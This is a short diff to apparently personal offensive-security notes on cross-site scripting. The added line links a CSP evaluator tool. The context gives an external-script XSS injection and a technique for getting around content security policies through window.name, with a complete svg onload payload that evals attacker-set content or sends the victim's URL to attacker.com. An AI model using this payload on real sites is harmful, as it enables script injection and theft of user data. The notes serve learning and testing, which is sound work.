@@ -53,6 +53,7 @@ pagetitle: XSS
 - Then, just host the file and XSS using `<script src=http://localhost/file.js></script>`
 
 **Getting around CSPs**
+- Automatic CSP tester: [https://csp-evaluator.withgoogle.com/](https://csp-evaluator.withgoogle.com/)
 - Since CSPs will prevent loading arbitrary scripts, we have to be a bit creative and use window properties
   - Window properties will persist across pages, so we can redirect a user to an attacker site, set the content, and redirect back
 - An example payload: `<svg/onload="(name&&eval(self.name))||(location='//attacker.com/?b='+escape(location))">`
